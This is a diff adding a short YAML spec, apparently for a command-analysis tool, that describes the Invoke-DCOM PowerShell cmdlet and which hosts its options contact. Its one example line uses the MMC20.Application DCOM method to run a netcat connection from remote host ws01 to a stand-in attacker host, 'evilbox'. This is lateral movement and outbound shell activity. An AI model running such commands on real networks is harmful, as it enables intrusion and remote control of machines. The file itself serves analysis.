@@ -1,0 +1,12 @@
+names: [invoke-dcom]
+# `-Command` runs on `-ComputerName`
+syntax: powershell
+common: cmdlet
+options:
+  "-computername": {kind: host, forms: [bare]}
+  "-command": {kind: line, where: target, shell: cmd}
+  "-method": {kind: setting}
+examples:
+  - line: "Invoke-DCOM -ComputerName ws01 -Method MMC20.Application -Command 'nc evilbox 80'"
+    contacts: [ws01, evilbox]
+    runs: [invoke-dcom]
